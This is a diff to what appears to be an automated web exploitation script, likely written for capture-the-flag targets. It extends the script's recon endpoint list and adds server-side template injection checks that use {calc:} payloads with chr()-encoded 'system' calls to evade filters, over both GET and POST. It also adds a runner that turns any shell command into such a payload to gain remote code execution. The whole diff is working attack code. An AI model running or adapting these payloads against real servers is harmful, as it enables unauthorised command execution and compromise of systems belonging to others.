@@ -79,6 +79,7 @@ RECON_PATHS = [
     '/','/robots.txt','/diag.php','/diag','/ping.php','/ping','/cmd','/exec',
     '/debug/eval','/api/','/api/index.php','/api/eval','/api/health',
     '/config','/api/config','/api/import','/template','/profile.php',
+    '/report.php','/report','/generate','/template.php','/render',
     '/admin','/admin/','/internal/','/internal/index.php',
     '/upload.php','/api/proxy','/backup',
     '/index.php','/flag.txt','/api/status','/login.php',
@@ -258,15 +259,60 @@ def _find_rce(target, eps, params):
                     v = {'path':path,'param':'cmd','payload':'id','technique':'auth_bypass','headers':hdrs}
                     return v, f'Auth bypass + CMDi on {path}'
 
-    # T3: SSTI [% %]
-    for path in ['/template','/profile.php','/render','/api/render']:
+    # T3: SSTI [% %] and {calc:} template injection
+    for path in ['/template','/profile.php','/render','/api/render','/report.php','/report','/generate']:
         if path not in eps:
             continue
-        for param in ['name','msg','template','content'] + params.get(path, []):
+        for param in ['name','msg','template','content','text','data'] + params.get(path, []):
+            # Classic SSTI
             pl = "[% __import__('os').system('id') %]"
             code, body = http_get(f'{target}{path}?{param}={urllib.parse.quote(pl)}')
             if code == 200 and is_rce(body):
                 return {'path':path,'param':param,'payload':pl,'technique':'ssti'}, f'SSTI on {path}?{param}='
+            # {calc:} eval injection via chr() bypass — try both GET and POST
+            chr_system = 'chr(115).chr(121).chr(115).chr(116).chr(101).chr(109)'
+            calc_pl = '{calc:' + chr_system + '}'
+            # Also try direct RCE: (chr(system))(chr(id))
+            chr_id = 'chr(105).chr(100)'
+            rce_direct = '{calc:(' + chr_system + ')(' + chr_id + ')}'
+            code_d, body_d = http_get(f'{target}{path}?{param}={urllib.parse.quote(rce_direct)}')
+            if code_d == 200 and is_rce(body_d):
+                return {'path':path,'param':param,'payload':rce_direct,'technique':'ssti_post'}, f'SSTI calc+chr() RCE on {path}?{param}='
+            # POST version
+            try:
+                post_data = urllib.parse.urlencode({param: rce_direct}).encode()
+                req = urllib.request.Request(f'{target}{path}', data=post_data,
+                    headers={'User-Agent':'Mozilla/5.0','Content-Type':'application/x-www-form-urlencoded'})
+                resp = urllib.request.urlopen(req, timeout=8)
+                body_p = resp.read().decode('utf-8', errors='replace')
+                if is_rce(body_p):
+                    return {'path':path,'param':param,'payload':rce_direct,'technique':'ssti_post'}, f'SSTI calc+chr() POST RCE on {path}?{param}='
+            except: pass
+            # GET
+            code, body = http_get(f'{target}{path}?{param}={urllib.parse.quote(calc_pl)}')
+            if code == 200 and 'system' in body:
+                rce_pl = '{calc:($f=' + chr_system + ')($f("id"))}'
+                code2, body2 = http_get(f'{target}{path}?{param}={urllib.parse.quote(rce_pl)}')
+                if code2 == 200 and is_rce(body2):
+                    return {'path':path,'param':param,'payload':rce_pl,'technique':'ssti'}, f'SSTI calc+chr on {path}?{param}='
+            # POST (many template engines use POST)
+            post_data = urllib.parse.urlencode({param: calc_pl}).encode()
+            try:
+                req = urllib.request.Request(f'{target}{path}', data=post_data,
+                    headers={'User-Agent':'Mozilla/5.0','Content-Type':'application/x-www-form-urlencoded'})
+                resp = urllib.request.urlopen(req, timeout=8)
+                body = resp.read().decode('utf-8', errors='replace')
+                if 'system' in body:
+                    rce_pl = '{calc:($f=' + chr_system + ')($f("id"))}'
+                    post_data2 = urllib.parse.urlencode({param: rce_pl}).encode()
+                    req2 = urllib.request.Request(f'{target}{path}', data=post_data2,
+                        headers={'User-Agent':'Mozilla/5.0','Content-Type':'application/x-www-form-urlencoded'})
+                    resp2 = urllib.request.urlopen(req2, timeout=8)
+                    body2 = resp2.read().decode('utf-8', errors='replace')
+                    if is_rce(body2):
+                        return {'path':path,'param':param,'payload':rce_pl,'technique':'ssti_post'}, f'SSTI calc+chr POST on {path}?{param}='
+            except:
+                pass
 
     # T4: YAML deser
     for path in ['/config','/api/import','/api/config']:
@@ -330,7 +376,20 @@ def _make_runner(target, vuln):
         elif t == 'auth_bypass':
             _, body = http_get(f'{target}{path}?cmd={urllib.parse.quote(command)}', headers=hdrs)
             return body
-        elif t == 'ssti':      pl = f"[% __import__('os').popen('{command}').read() %]"
+        elif t == 'ssti':
+            pl = f"[% __import__('os').popen('{command}').read() %]"
+        elif t == 'ssti_post':
+            chr_sys = 'chr(115).chr(121).chr(115).chr(116).chr(101).chr(109)'
+            chr_cmd = '.'.join(f'chr({ord(c)})' for c in command)
+            pl_str = '{calc:(' + chr_sys + ')(' + chr_cmd + ')}'
+            post_data = urllib.parse.urlencode({param: pl_str}).encode()
+            try:
+                req = urllib.request.Request(f'{target}{path}', data=post_data,
+                    headers={'User-Agent':'Mozilla/5.0','Content-Type':'application/x-www-form-urlencoded'})
+                resp = urllib.request.urlopen(req, timeout=8)
+                return resp.read().decode('utf-8', errors='replace')
+            except:
+                return ''
         elif t == 'yaml':      pl = f'!!python/object/apply:subprocess.check_output [["{command}"]]'
         elif t == 'expression': pl = command
         elif t == 'spel':
